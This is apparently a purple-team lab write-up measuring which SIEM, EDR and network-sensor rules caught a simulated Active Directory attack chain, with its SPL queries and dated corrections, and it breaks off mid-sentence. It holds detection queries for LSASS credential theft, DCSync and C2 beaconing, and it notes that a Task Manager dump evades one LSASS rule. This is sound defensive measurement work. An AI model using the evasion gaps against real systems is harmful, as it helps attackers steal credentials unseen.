@@ -1,0 +1,1336 @@
+# v4 Coverage Matrix, part 1 - before hardening, 6 November 2026
+
+[The verdicts](coverage-matrix.md) · next: [part 2, the hardening](coverage-matrix-2-hardening.md)
+
+The attack against the un-hardened domain: what every rule did, with the query that was run and the result it gave.
+
+## Before-run - un-hardened baseline, 6 Nov 2026
+
+Chain executed 6 November, roughly 11:03 to 17:06 CET. Fifteen attack-facing searches; the
+three pipeline-health searches are not detection cells and are not listed.
+
+| # | Rule | Phase | Before | Mark |
+| - | ---- | ----- | ------ | ---- |
+| 1 | LOLBin Execution (CIM tstats) | 3 | N/E | - |
+| 2 | C2 Beacon from User-Writable Path | 5b | **✓ fires (SPIDERMAN; THEPUNISHER below threshold) - and one allowlist gap** | M |
+| 3 | Kerberoasting RC4 Service Ticket | 4a | **✗ silent - by design, the roast was AES** | M |
+| 4 | Kerberoasting User-SPN (etype-agnostic) | 4a | **✓ fires** | M |
+| 5 | Password Spray (multi-user from one source) | 2 | **✗ silent - one account below threshold** | M |
+| 6 | Spray Success (4771 then 4768 same source) | 2 | **✓ fires - and one false positive** | M |
+| 7 | SAM Hive Dump via reg save | 9b | N/E | - |
+| 8 | DCSync from non-DC | 9c | N/E - **and its input does not exist**, see below | - |
+| 9 | Scheduled Task Persistence | 10 | **✓ fires - 1 of 1, no false positives** | M |
+| 10 | LSASS Access (credential theft mask) | 8 | **✓ fires** | M |
+| 11 | Kerbrute User Enumeration (4768 error 0x6) | 1 | **✗ silent - structural** | M |
+| 12 | Verify Account Lockout (post FGPP) | 2 | **✓ fires, output unusable** | M |
+| 13 | RC4 Anomaly (post AES enforcement) | 4a | **✗ silent - nothing to anomaly on yet** | M |
+| 14 | Sliver C2 Beacon by JA4 Fingerprint | 5a | **✓ fires on one of two hosts** | M |
+| 15 | Large Outbound Transfer | 11, 12 | **✓ fires on both exfils - and ~~one false positive~~** on a third row, [Defender uploading the implant](coverage-matrix-5-after-the-runs.md#the-126-mb-upload-was-defender-sending-the-labs-implants-to-microsoft) (28 Dec 2026) | M |
+
+Two phases ran and have **no Splunk row at all**, because no Splunk search covers them. Both are
+measured below:
+
+| Phase | Shipped coverage | Before |
+| ----- | ---------------- | ------ |
+| 6 - Pass-the-Ticket | **none, in any layer** | attack confirmed; nothing alerts |
+| 7 - WinRM lateral movement | Sigma only, [`v3_ndr.yml`](../detections/sigma/v3_ndr.yml) | logic matches 6 of 7 connections; **not deployed, nothing alerts** in Splunk ([Wazuh did](coverage-matrix-5-after-the-runs.md#winrm-was-alerted-on-in-both-runs-at-level-4)) |
+
+**Phase 7's wording was corrected.** An earlier version of this table read "✓ fires on 6 of 7
+connections", which is wrong in a way worth keeping visible. The WinRM rule is Sigma - portable
+rule content - with no corresponding saved search in the Splunk app, and
+[the week's alert history](#the-alert-history-which-this-column-should-have-read-first) contains
+no WinRM entry. What was measured is the rule's logic matching the data, by translating it to SPL
+by hand. ~~Nothing on this estate would have alerted.~~ Those two readings look identical in a
+coverage table and are not the same thing. (Corrected 26 December 2026: Wazuh's own `92110`
+[alerted on it at level 4](coverage-matrix-5-after-the-runs.md#winrm-was-alerted-on-in-both-runs-at-level-4).)
+
+**The column is complete: twelve measured, three N/E.** ~~Seven fire, five are silent.~~ Eight fire, four are silent.
+
+The split that matters is not fires-versus-silent. It is that **four of the ~~seven~~ eight that fire are
+defective in ways a tick in this column would hide**:
+
+| Rule | Fires on the attack, and also... |
+| ---- | ------------------------------ |
+| `#6` Spray Success | benign clock skew, ninety minutes before the chain |
+| `#12` Verify Account Lockout | cannot say which account was locked - both output columns empty |
+| `#2` C2 Beacon | `OneDrive\Update\OneDriveSetup.exe`, an allowlist gap |
+| `#15` Large Outbound | 12.5 MB ~~of ordinary Microsoft HTTPS~~ to one Microsoft address, on a placeholder threshold. (28 Dec 2026: [it was Defender uploading the implant](coverage-matrix-5-after-the-runs.md#the-126-mb-upload-was-defender-sending-the-labs-implants-to-microsoft)) |
+
+Of the five silent, three are silent for reasons that are correct or by design (`#3`, `#11`,
+`#13`), one is silent by a single account (`#5`), and **none are silent because the rule is
+wrong.** That is the opposite of the v3 result, where rules failed by being wrong; here they
+fail by being imprecise, which is harder to see and is why every cell carries its query.
+
+> **Corrected 28 December 2026.** The table above has eight rows that fire (`#2`, `#4`, `#6`, `#9`, `#10`, `#12`, `#14`,
+> `#15`) and four that are silent (`#3`, `#5`, `#11`, `#13`). This section counted seven and five. And one of the
+> four was silent because the rule was wrong: until 10 November `#13`
+> [read the wrong message type](investigations/CASE-03-rc4-wrong-message-type.md). The other three are silent for the reasons given.
+
+**This table is Splunk alone, and one of its verdicts does not survive that.** `#5` reads
+`✗ silent`, which is true of the rule and false as a statement about the estate: Wazuh detects
+that spray. [The other three layers](#the-other-three-layers-measured-6-nov-2026) are measured
+below for the phases this pass covered, and they also close `#11` as a four-layer gap rather than
+a two-layer one. Read the two tables together; either alone misleads in a different direction.
+
+Three cells are N/E by decision rather than by accident. A phase runs in the before-run only if
+a shipped rule measures it **and** the after-run will run it too; dropping a phase from one
+column alone would make the comparison asymmetric, so it is dropped from both. Phases 3 and 9b
+were not executed. Phase 9c was attempted in an earlier run and failed at RPC 1825, and
+repairing it mid-measurement would change the estate between columns.
+
+> **Measured, 9 Nov 2026 - `#8`'s input has never existed, which is a second and independent
+> reason that cell is empty.** The rule was recorded as `N/E` because the attack failed at
+> RPC 1825. Checking the audit configuration before bundle 1 turned up the other half.
+>
+> `Purple - DCSync from non-DC` reads `EventCode=4662` and requires `Properties` to contain one
+> of three replication control-access GUIDs. Those are written by the **Directory Service Access**
+> subcategory, and `auditpol /get /category:*` shows it **disabled on all three hosts**.
+>
+> `4662` events do exist - 887 on HYDRA-DC, 512 on SPIDERMAN, 254 on THEPUNISHER over seven days,
+> the most recent minutes old. None of them is the right kind:
+>
+> | Host | With a replication GUID | Object types actually seen |
+> | ---- | ----------------------- | -------------------------- |
+> | HYDRA-DC | **0** | `WMI Namespace` |
+> | SPIDERMAN | **0** | `WMI Namespace`, `SecretObject` |
+> | THEPUNISHER | **0** | `WMI Namespace`, `SecretObject` |
+>
+> WMI object access and LSA secret access - monitoring-agent traffic, the same class of
+> background noise as the `4674` floor in `#5`. The rule's filter can never match them.
+>
+> **So this is a high-fidelity rule, scheduled, enabled, marked "always investigate", whose input
+> stream has been empty for its whole life** - the v3 Wazuh pattern a third time, found a third
+> way. And the benign baseline's row for it reads `0 alerts | 778 × 4662 | threshold measured`,
+> which is the trap: 778 is a real count of a real event code and it looked like the benign volume
+> the rule sits on. It is not the rule's input. **A measured number that looks like coverage and
+> is not** - exactly the failure mode catalogued in the method section above, this time from an
+> event-content mismatch rather than a query mistake.
+>
+> **This gives bundle 1 the only concrete capability change in it.** Enabling
+> `Directory Service Access` with a SACL on the domain naming context is what makes `#8`'s input
+> exist for the first time. The cell stays `N/E` afterwards - the attack still fails at RPC 1825 -
+> but it moves from *"untestable because nothing is logged"* to *"untestable because the attack
+> does not work"*, and those are different gaps with different fixes.
+
+## The alert history, which this column should have read first
+
+Every cell above was measured by re-running a search. That was the right method and it was not
+the only one available: the scheduled rules track their own triggered alerts, and nobody had
+looked.
+
+```spl
+index=_audit action=alert_fired earliest=-7d latest=now
+| stats count min(_time) as first max(_time) as last by ss_name
+| sort -count
+```
+
+| `ss_name` | fired | first | last |
+| --------- | ----- | ----- | ---- |
+| **`Kerberoasting Detection - TGS Source Anomaly`** | **28** | 31 Oct 14:00 | 7 Nov 01:00 |
+| `Purple - Spray Success` | **2** | 6 Nov 09:40 | 6 Nov 11:40 |
+| `Purple - C2 Beacon from User-Writable Path` | 1 | 6 Nov 12:10 | - |
+| `Purple - Kerberoasting User-SPN Ticket` | 1 | 6 Nov 11:50 | - |
+| `Purple - LSASS Access` | 1 | 6 Nov 17:10 | - |
+| `Purple - Scheduled Task Persistence` | 1 | 6 Nov 17:20 | - |
+| `Purple - Sliver C2 Beacon by JA4 Fingerprint` | 1 | 6 Nov 12:10 | - |
+| `Purple - Wazuh Sensor Health` | 1 | 6 Nov 09:08 | - |
+
+**It confirms the column independently.** Five attack cells recorded as `✓ fires` have a triggered
+alert in the next scheduling cycle after the attack: the roast at 11:48 and `#4` at 11:50, the
+beacon window 12:04-12:09 and both C2 rules at 12:10, the LSASS read at 17:06 and `#10` at 17:10,
+the task at 17:19 and `#9` at 17:20. Nothing contradicts a verdict reached by re-running, which
+is worth having - the two methods could have disagreed and did not. `Purple - Wazuh Sensor Health`
+firing once at 09:08 is the estate coming up, which is correct behaviour for it.
+
+**`Purple - Spray Success` fired twice, and the second one is the false positive.** 11:40 is the
+attack. **09:40 is the clock-skew row** recorded in `#6` - SPIDERMAN, `0x25` failures plus
+successful TGTs inside ten minutes. So that false positive is not a shape the rule *could*
+mistake, which is how `#6` describes it. **It was delivered.** This estate sent an analyst a spray
+alert for ordinary authentication that failed on time drift.
+
+**And the loudest rule on this instance is not in this repository.**
+`Kerberoasting Detection - TGS Source Anomaly` fired 28 times in seven days - more than every
+documented rule combined, which managed eight. It is owned by `admin` and shared `user`, so it
+lives in a private namespace and appears in no inventory taken from the admin account. It is not
+in `purple_lab`, not in `savedsearches.conf`, and not in this matrix.
+
+### The undocumented rule, measured
+
+```
+index=* EventCode=4769
+| eval src=replace(Client_Address, "::ffff:", "")
+| where NOT match(Service_Name, "\$$") AND Service_Name!="krbtgt" AND src!="::1"
+| lookup userhost Account_Name OUTPUT expected_ip
+| lookup enc_types enc_code AS Ticket_Encryption_Type OUTPUT enc_name, risk
+| eval anomaly=if(isnull(expected_ip), "NOT IN LOOKUP", if(src!=expected_ip, "HIGH", "OK"))
+| where anomaly!="OK"
+```
+
+Hourly, enabled, `alert_threshold = 0` with `greater than` so any row fires, `alert.track` on,
+`actions` empty.
+
+**Its approach is better than `#4`'s in one real way.** `#4` carries its allowlist in the search
+text as a hard-coded principal, SPN and two addresses. This one uses a lookup mapping accounts to
+expected source hosts, so it generalises past three users and needs no edit to add one. That is
+arguably the design `#4` should have had.
+
+**And three properties together make it worse than no rule.** The `NOT IN LOOKUP` branch fires on
+every account the table does not cover, so its alert volume is a function of a lookup's
+completeness rather than of anything an attacker did. The threshold of zero means one row
+triggers. And `actions` is empty, so twenty-eight firings went into a list and notified nobody.
+
+That is the v3 Wazuh pattern exactly - *it loaded, reported as coverage, and was discarded* - with
+the difference that this one has a measurable history, and the history says it has been firing
+every few hours for a week while being invisible to every inventory.
+
+**Two dependencies outside version control.** It needs the `userhost` and `enc_types` lookups,
+which exist on the instance and nowhere in this repository. Transcribed into the app it would not
+run, and nothing in the repo records that those tables are part of this estate's detection logic.
+
+### What else is on the instance
+
+```spl
+| rest /servicesNS/-/-/saved/searches splunk_server=local
+| search eai:acl.app="search" NOT eai:acl.owner="nobody"
+| table title eai:acl.owner eai:acl.sharing disabled is_scheduled cron_schedule
+```
+
+Twenty-three saved searches outside `purple_lab`, named like detections -
+`LSASS Access - notepad.exe injection`, `C2 Injection - Sliver notepad.exe`,
+`Sliver C2 - JA4 Fingerprint Detection`, `V3 - Kerberoasting SQLService` among them. Their state:
+
+| State | Count | Effect |
+| ----- | ----- | ------ |
+| enabled **and** scheduled | **1** | runs - the rule above |
+| scheduled but `disabled=1` | 6 | never runs |
+| enabled but `is_scheduled=0` | 16 | saved queries, not detections |
+
+**An inventory that counted titles would report 38 detections where 16 run.** Twenty-two are
+inert and several duplicate shipped rules by name, which is the trap: the names are the names of
+real detections, and reading the list tells you nothing about whether anything fires.
+
+**This resolves a worry rather than creating one.** `LSASS Access - notepad.exe injection` and
+`C2 Injection - Sliver notepad.exe` match what `#10` measured exactly, and had either been
+scheduled, a cell recorded as "fires via `#10`" could have been firing from somewhere
+undocumented. Neither is scheduled. The cells stand.
+
+**What does not stand is this matrix's scope sentence.** It was built from the shipped app, and
+"the fifteen attack-facing searches" is true of `purple_lab` and false of the estate. Sixteen
+scheduled detections run here, one of them undocumented and by far the noisiest.
+
+### And the same trap caught this measurement
+
+`| rest /services/alerts/fired_alerts` returned **zero rows** for the undocumented rule while
+`_audit` showed twenty-eight firings. `/services/` resolves in the current user's namespace and
+the rule is in another user's private one. The `/servicesNS/-/-/` form used for `saved/searches`
+above was the correct one and was not used here.
+
+This is the [v3 `| rest` finding](../detections/README.md) - *an inventory that changes with the
+login is not an inventory* - reproduced a third time, during the investigation of itself, by
+someone who had just written it down. The lesson is not that the trap exists. It is that knowing
+about it does not prevent walking into it, which is the argument for controls rather than care.
+
+**Re-run with the namespace wildcard, the two counters reconcile:**
+
+| Source | Kerberoasting rule | `purple_lab` rules | Total |
+| ------ | ------------------ | ------------------ | ----- |
+| `_audit action=alert_fired`, 7 days | 28 | 8 | 36 |
+| `/servicesNS/-/-/alerts/fired_alerts` | 9 | 8 | 17 |
+
+The gap is retention, not disagreement: `fired_alerts` lists triggered alerts that have not yet
+expired, `_audit` logs the event. The eight `purple_lab` firings are all from 6 November and all
+still listed; nineteen of the Kerberoasting rule's twenty-eight have aged out, which is itself a
+measure of how long it has been firing.
+
+**And one row in that endpoint nearly became a sixth bad reading.** It returns an entry with
+`title` of `-`, no owner, no app, and `triggered_alert_count = 17` - the largest number in the
+table. It is the aggregate, not an unnamed rule: `9 + 2 + (6 × 1) = 17`. The arithmetic is what
+established that, and without it "a nameless rule fired seventeen times" would have been the
+natural reading of a row that looks exactly like the others.
+
+## Defender, the fifth layer nobody counted - measured 9 Nov 2026
+
+The layer table below has four columns: Splunk, Wazuh, Suricata, Zeek. There is a fifth running
+on every Windows host in this estate, and it has no cell anywhere in this matrix.
+
+While verifying LSA Protection for bundle 2, an administrator ran Task Manager's built-in
+**Create dump file** against `lsass.exe` on SPIDERMAN. Microsoft Defender caught it behaviourally
+and said so on the console:
+
+```
+Behavior:Win32/DumpLsass.C!attk      Severe      9 Nov 2026 20:30      Active
+```
+
+**That detection never reached the SIEM**, and the reason is an ingest gap rather than a rule
+gap:
+
+```spl
+index=main source="WinEventLog:Microsoft-Windows-Windows Defender/Operational" earliest=-7d latest=now
+| stats count min(_time) as first max(_time) as last by host
+```
+
+| host | events, 7 days |
+| ---- | -------------- |
+| THEPUNISHER | 187 |
+| SPIDERMAN | **0** |
+| HYDRA-DC | **0** |
+
+Defender's operational channel is forwarded from **one of three hosts**. The detection happened
+on one of the two that do not forward it. And the host that does forward sends only `2001`,
+`5007` and `1152` - signature updates and configuration changes. ~~**Not one detection event
+(`1116`/`1117`) exists in the index from any host.**~~
+
+> **That sentence is false, and the correction is worse than the original finding. Measured 10
+> November 2026**, when the channel was forwarded from all three hosts as bundle 5b's prerequisite.
+> Two `1116`/`1117` events from THEPUNISHER were in the index already, and `_indextime` shows when
+> they arrived:
+>
+> | `_time` | indexed at | Host | Event | Path |
+> | ------- | ---------- | ---- | ----- | ---- |
+> | 6 Nov 16:24:58.863 | **6 Nov 16:24:59** | THEPUNISHER | `1116` | `C:\Users\Public\MicrosoftEdgeUpdate.exe` |
+> | 6 Nov 16:25:31.535 | **6 Nov 16:25:32** | THEPUNISHER | `1117` | `C:\Users\Public\MicrosoftEdgeUpdate.exe` |
+>
+> **One second from event to index, on the day of the measured attack run.** `MicrosoftEdgeUpdate.exe`
+> under `C:\Users\Public` is the Sliver implant under a masquerading name, and the parent process
+> recorded by Defender is `wsmprovhost.exe` - WinRM, the lateral-movement path. `1117` means
+> Defender did not merely detect it, it acted.
+>
+> So the Defender finding splits in two, and only half of it is an ingest gap:
+>
+> - **On SPIDERMAN and HYDRA-DC**, the channel was not collected at all. A genuine ingest gap.
+> - **On THEPUNISHER**, the detection was in Splunk in real time and **nobody queried for it.** An
+>   analysis gap, which is the more uncomfortable of the two: no configuration change was needed to
+>   see it, only the question.
+>
+> This is the same shape as
+> [CASE-07](investigations/CASE-07-the-loudest-rule-is-not-in-the-repo.md) - 28 firings from a rule
+> in nobody's inventory - and as the six alerts with zero responses. The data was present; the
+> question was not asked. A matrix built from the sources someone remembered to look at cannot find
+> the ones they forgot.
+
+So Defender is detecting credential theft on this estate, correctly and at severity *Severe*, and
+**on two of three hosts** the SIEM had never seen it do so - while on the third it had, and no
+column recorded it.
+
+### What the backfill delivered, 10 November 2026
+
+`start_from = oldest` with `current_only = 0` pulled the whole existing channel on both newly
+forwarded hosts. Eleven `1116`/`1117` events now exist where the matrix recorded none; nine of them
+arrived today with historical timestamps:
+
+| `_time` | Host | Event | Detail |
+| ------- | ---- | ----- | ------ |
+| 22 Oct 14:16:26-14:16:54 | SPIDERMAN | `1116` ×2, `1117` | `C:\Temp\MicrosoftEdgeUpdate.exe` - the implant, detected and acted on during the **v3** run |
+| 6 Nov 16:24:58-16:25:31 | THEPUNISHER | `1116`, `1117` | already indexed; see the correction above |
+| 9 Nov 20:30:14-20:30:59 | SPIDERMAN | `1116` ×4, `1117` ×2 | `behavior:_process: C:\Windows\System32\Taskmgr.exe, pid:9260` and `file:_...\Temp\lsass.DMP` |
+
+**The 9 November rows are Defender's own corroboration of the taskmgr bypass.** Bundle 2's write-up
+established from `GrantedAccess` masks that Task Manager's *Create dump file* is a complete bypass
+of `#10`'s exclusion; Defender independently recorded the same action, named the process, named the
+dump file, and acted on it - and the SIEM could not see any of it. Two layers reached the same
+conclusion about the same action and neither could tell the other.
+
+**And the implant was caught on two separate runs, three weeks apart**, on two different hosts,
+under two different paths. Defender has been the most consistently effective control in this estate
+across the whole project, and it is the one with no cell in the matrix.
+
+**A field-extraction gap, owed.** `Threat_Name`, `Severity_Name` and `Action_Name` are empty on
+every one of these events - the `WinEventLog:Defender` sourcetype has no extractions for them. The
+evidence is readable only out of `Path` and `Process_Name`, so `Behavior:Win32/DumpLsass.C!attk`,
+which the console displayed plainly, is not a searchable value in the index. A Defender column needs
+this fixed or it will have nothing to put in it.
+
+**Consequence for measurement discipline, stated rather than discovered later.** The backfill
+inserted events with timestamps from 14 October onward. Any earlier window re-queried from now on
+will contain Defender events it did not contain when it was first measured - including the 6
+November attack window. That is a declared change to what the before column can see, accepted
+because 5b is unmeasurable without it, and it is the second such exemption in v4 after `#13`.
+
+**This is the v3 Wazuh finding in a new product.** That run recorded *"a Sysmon ingestion gap left
+the EDR blind on two of three hosts"*. Here a second EDR is blind to the SIEM on two of three
+hosts, found two years of lab-time later, by an action taken for an unrelated reason.
+
+Owed, and not done now: forward `Microsoft-Windows-Windows Defender/Operational` from all three
+hosts, and give the matrix a Defender column. Both are additions rather than rule changes, but
+adding a detection source mid-measurement changes what the after column can see, so they wait
+for step 8. (28 December 2026: the channel has come from all three hosts [since 10 November](#what-the-backfill-delivered-10-november-2026),
+and three rules read it now. A column of its own it never got.)
+
+## The other three layers, measured 6 Nov 2026
+
+The table above is Splunk only. This one is not, and it changes what two of those cells mean.
+Measured independently, by a second pass that had the raw evidence and deliberately did **not**
+read the column above first - which is the whole reason its disagreements are worth anything.
+It covers the phases that pass measured: 1, 2, 4, 11 and 12.
+
+| Phase | Splunk | Wazuh | Suricata | Zeek |
+| ----- | ------ | ----- | -------- | ---- |
+| 1 enum | ✗ no `0x6` | ✗ silent | `krb5` logging only | ✓ 59 unknown principals |
+| 2a/2b spray | ✗ silent (3 of 5) | **✓ `60205` level 10** | `krb5` logging only | ✓ 14 pre-auth fails + 1 success |
+| 2c lockout | ✓ fires, output empty | **✓ `60115` level 9** | - | ✓ 5 `CLIENT_REVOKED` |
+| 4 roast | ✓ fires | ✗ silent | **✓ `weak_encryption` ×2** | ✓ NDR Kerberoast rule fires |
+| 11/12 exfil | ✓ fires | n/a - host EDR sees no byte volume | ✓ visibility, no signature | ✓ `conn.log` |
+
+> **Added 26 December 2026.** Phases 5, 6, 7, 8 and 10 are now measured
+> [for the same layers](coverage-matrix-5-after-the-runs.md#the-before-columns-other-three-layers-phases-5-to-10). And the Suricata column above
+> is evidence only: the sensor [has never had a signature loaded](coverage-matrix-5-after-the-runs.md#suricata-has-never-had-a-signature-loaded), so "no signature" was the only
+> answer it could give.
+
+**The spray cell changes meaning.** `#5` is silent in Splunk because the spray yields three
+countable accounts against a threshold of five. Wazuh `60205` - *Multiple Windows audit failure
+events* - fires at level 10 on the same minute. **The estate detected the spray; the Splunk rule
+did not.** A single-source matrix would have recorded this phase as a miss, and it was not one.
+
+That is the strongest argument in this document for building the matrix from the shipped
+detection content rather than from one tool, and it was produced by the layer the column had been
+ignoring.
+
+**Two things keep it honest.** `60205` is a *built-in* Wazuh rule, not one of the seven custom
+ones, and "multiple audit failures" is generic by construction - it fires on a burst of failures
+whatever caused them. So this is coverage by genericity, not precision, and its false-positive
+rate in this estate is **unmeasured**: the benign baseline covered the fifteen Splunk searches and
+nothing in Wazuh. Until that number exists, the honest claim is that Wazuh saw the spray, not
+that Wazuh is a reliable spray detection here.
+
+**The lockout cell gains the field Splunk cannot give it.** `#12` fires and reports two empty
+columns. Wazuh `60115` - *User account locked out* - fires at level 9 on the same event. If it
+carries the account name, the pairing is the answer to `#12`'s defect without touching the Splunk
+rule at all; that is open and listed below.
+
+**Phase 1 gets worse, and more conclusive.** Wazuh is also silent - its built-in authentication
+failure rules key on `4771`, which enumeration never produces. So the enum is invisible to
+Windows, invisible to Wazuh, visible to Suricata only as `krb5` traffic with no alert, and fully
+recorded by Zeek, where no shipped rule acts on it. **Four layers measured, one has the evidence,
+none alerts.** The `#11` cell previously asserted that gap from two layers; it is now measured
+across all four.
+
+**Phase 4 reproduces a v3 reversal rather than discovering something.** Suricata raises
+`applayer/weak_encryption` twice at 11:48:12 on an AES-256 roast. That looks contradictory and is
+not: the signature fires on what the client *offers* in negotiation, and `impacket` advertises
+RC4 among its supported etypes even when the KDC issues `0x12`. This lab already argued the
+opposite and was wrong -
+[what `weak_encryption` actually fires on](../v3/README.md#what-weak_encryption-actually-fires-on)
+is the v3 write-up of that reversal. It now has an independent reproduction, from a measurement
+taken without reference to it.
+
+The practical value is a detection angle the Splunk rules do not have: `#3` keys on the issued
+etype and goes silent on an AES roast by design, while Suricata flags the *request*. A roast is
+visible at the network layer **regardless of what the KDC issues.**
+
+**The roast converges on three layers inside 140 ms:**
+
+| Layer | Timestamp | What it saw |
+| ----- | --------- | ----------- |
+| Suricata | 11:48:12.373, .384 | `applayer/weak_encryption` ×2 |
+| Zeek | 11:48:12.382 | TGS, `fcastle/MARVEL.LOCAL` → `MARVEL.LOCAL\SQLService` |
+| Splunk | 11:48:12.502 | `4768`, `fcastle`, **`0x17`** - the TGT, RC4 |
+| Splunk | 11:48:12.513 | `4769`, `SQLService`, `0x12` - the TGS, AES |
+
+The two network sensors sit about 120 ms ahead of the DC's own log, and the DC's two events are
+11 ms apart in the order Kerberos requires: ticket-granting ticket, then service ticket. Nothing
+here needed correlating by hand - three independent sensors agree on one event to within a
+seventh of a second.
+
+**One caveat on reading that ordering too closely.** These are four timestamps from three hosts
+with independent clocks, and Zeek writes a `kerberos.log` line when it closes a transaction
+rather than when the first packet lands. The convergence inside 140 ms is solid; the internal
+sequence across sensors is not evidence on its own. The ordering that *is* evidence is the
+11 ms between `4768` and `4769`, because both come from the same host and the same log.
+
+The RC4 TGT in that table is the finding `#13` turns on: the louder cryptographic signal arrived
+eleven milliseconds before the ticket that triggered an alert, and no rule read it.
+
+**Incidental: Wazuh independently confirms three things this column already held.** These were
+measured blind, by a pass that had not read the cells they corroborate:
+
+| Wazuh rule | Level | Confirms |
+| ---------- | ----- | -------- |
+| `100200` | 12 | the LSASS read in `#10` |
+| `100210` | 12 | the `\Updater` task in `#9` |
+| `92203`, `92213` | 6, 15 | the beacon path in `#2`, naming `C:\Temp\GlobalProtect_Update.exe` outright |
+
+`92213` is *executable dropped in a folder commonly used by malware*, at level 15 - the highest
+severity anything produced in this run. **And the implant drop has no cell in this matrix**, in
+any column, because no Splunk search covers it. Two Wazuh rules caught the loudest event of the
+chain and the table above has nowhere to put it. That is the same structural gap as phase 7, found
+from the other direction.
+
+> **Corrected 26 December 2026.** `92203` named the implant. `92213` did not: all seven of its rows that day
+> between 11:00 and 17:50 are [a file PowerShell writes when it starts](coverage-matrix-5-after-the-runs.md#92213-at-level-15-is-powershell-starting-not-the-implant). The highest level on the
+> implant itself is `92207` at 12, for the copy that reached THEPUNISHER at 16:24.
+
+**A one-event wire-versus-endpoint gap, measured on both sides.** Zeek records 5
+`KDC_ERR_CLIENT_REVOKED` from `.133`. The endpoint holds four, timestamped:
+
+```
+11:32:06.001  tstark  .133  0x12
+11:32:06.003  tstark  .133  0x12
+11:32:06.157  tstark  .133  0x12
+11:32:06.161  tstark  .133  0x12
+```
+
+(`Failure_Code=0x12` here is `KDC_ERR_CLIENT_REVOKED`, not to be confused with
+`Ticket_Encryption_Type=0x12`, which is AES-256 and appears all over `#3` and `#4`. Same hex,
+different field, opposite meaning.)
+
+So one revoked attempt crossed the wire and was never written to the Windows log. It is a single
+event inside a 160-millisecond burst, so a boundary or a dedup is possible and it is not claimed
+as proven. But it is the same shape as the much larger gap in `#5` and the total one in `#11`,
+and it is the pattern this lab has recorded before as
+[the network seeing what the endpoint missed](../v3/README.md#findings): across three Kerberos
+cells in this column, every discrepancy runs the same direction. **The wire holds more than the
+log, never less.**
+
+**The second pass caught itself making the same mistake this column has made twice.** Its first
+Suricata query grouped by `alert.signature`, which is null for `flow` and `http` events, and
+returned nothing - read at face value that is "Suricata is blind to the exfil", and it is false.
+The corrected query shows Suricata recorded the transfer as `flow`, `http` and `fileinfo`, the
+last meaning it captured the file itself. Third instance in this project of a query returning
+empty for a reason that has nothing to do with the estate, now across two independent passes.
+The pattern is the finding: **an empty result is a claim about a query until a control proves it
+is a claim about the world.**
+
+---
+
+## Cell detail
+
+### #2 - C2 Beacon from User-Writable Path, phase 5b: ✓ fires on SPIDERMAN
+
+This cell had three ways to come out empty and only one of them would have been about the rule,
+so the controls came first. The rule runs over the `Network_Traffic` CIM model rather than a raw
+sourcetype, and this lab has already shipped a rule that queried a model which never received the
+events it needed.
+
+**Control: the telemetry exists.**
+
+```
+index=main sourcetype=XmlWinEventLog EventCode=3 earliest=-1d latest=now
+| stats count values(DestinationIp) as dests by Image
+| sort -count
+```
+
+`C:\Temp\GlobalProtect_Update.exe` - 12 events, every one to `192.168.182.133`. Sysmon has it.
+
+**Control: the model holds the path in a form the rule's pattern matches.** The `app` values come
+back as `C:\Temp\GlobalProtect_Update.exe` - single backslashes, ordinary case - so `*\\Temp\\*`
+matches. No silent normalisation mismatch, which was the real risk.
+
+**The rule, verbatim** (including the `where NOT` OneDrive allowlist, which an earlier run of this
+measurement omitted - the first version returned every OneDrive row the shipped rule suppresses):
+
+```
+| tstats summariesonly=false allow_old_summaries=true count values(All_Traffic.dest_port) as dest_ports
+    from datamodel=Network_Traffic.All_Traffic
+    where (All_Traffic.app="*\\Temp\\*" OR All_Traffic.app="*\\AppData\\*" OR All_Traffic.app="*\\ProgramData\\*" OR All_Traffic.app="*\\Users\\Public\\*")
+    by All_Traffic.src All_Traffic.dest All_Traffic.dest_port All_Traffic.app _time span=1m
+| rename "All_Traffic.*" AS *
+| where NOT (like(app,"%\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe")
+      OR like(app,"%\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe")
+      OR like(app,"%\\AppData\\Local\\Microsoft\\OneDrive\\%\\OneDrive.Sync.Service.exe"))
+| stats count dc(_time) as beacons earliest(_time) as firstTime latest(_time) as lastTime by src dest dest_port app
+```
+
+| src | dest | port | app | beacons | window | verdict |
+| --- | ---- | ---- | --- | ------- | ------ | ------- |
+| SPIDERMAN | `-` | 443 | `C:\Temp\GlobalProtect_Update.exe` | 6 | 6 Nov 12:04-12:09 | **true positive** |
+| THEPUNISHER | `-` | 443 | `C:\Temp\GlobalProtect_Update.exe` | 1 | 6 Nov 16:48 | **true positive** |
+| THEPUNISHER | `-` | 443 | `OneDrive\Update\OneDriveSetup.exe` | 2 | 2 Nov | **false positive** |
+| THEPUNISHER | akamai | 80 | `OneDrive\Update\OneDriveSetup.exe` | 1 | 2 Nov | **false positive** |
+| SPIDERMAN | `-` | 8089 | `C:\Temp\nettest.exe` | 1 | 31 Oct | own test binary, outside the chain |
+
+**The strongest corroboration in this column.** SPIDERMAN's window here, 12:04 to 12:09, matches
+`#14`'s JA4 window of 12:04:15 to 12:09:15 to the minute - two independent telemetry paths,
+Sysmon `EventCode=3` through the CIM model and Zeek's TLS handshakes, agreeing on the same beacon.
+Six one-minute buckets against eleven handshakes is consistent: the handshakes cluster inside
+those minutes.
+
+**And the two C2 rules are complementary, which neither description says.** `#14` is silent on
+THEPUNISHER because one TLS handshake cannot clear `count > 5`. `#2` has THEPUNISHER, because it
+counts a process connecting from a user-writable path rather than a beacon interval. Together
+they cover both endpoints; **neither covers both alone.** The after-run should be read with that
+pairing in mind - a bundle that breaks one does not necessarily lose the host.
+
+> **Corrected 26 December 2026.** The `#2` query quoted above omits the shipped rule's final
+> `| where beacons > 5` (CASE-05 does the same), so the table's THEPUNISHER row (`beacons = 1`) is a
+> threshold-less result. Run verbatim, `#2` returns SPIDERMAN alone - the host `#14` also returns -
+> so the two are **not** complementary: both cover the beaconing host and neither returns
+> THEPUNISHER's single connect. ~~THEPUNISHER came in by WinRM lateral movement (phase 7; implant
+> parent `wsmprovhost`) and Defender quarantined it at 16:24, so it never sustained a beacon, and a
+> beacon rule is right not to fire on one connect. Its detection is the implant drop (Wazuh `92213`,
+> level 15), Defender `1116/1117`, and the lateral path - not a beacon rule.~~
+>
+> **Corrected again the same day: the struck part mixes two implants.** The one that came over WinRM and
+> was removed by Defender at 16:24 is `MicrosoftEdgeUpdate.exe`. The single connect belongs to
+> `GlobalProtect_Update.exe`, written at 16:47:39 by a local PowerShell, and it held for 9.2 hours. A rule
+> that needs more than five connects cannot see a session like that, so THEPUNISHER is a
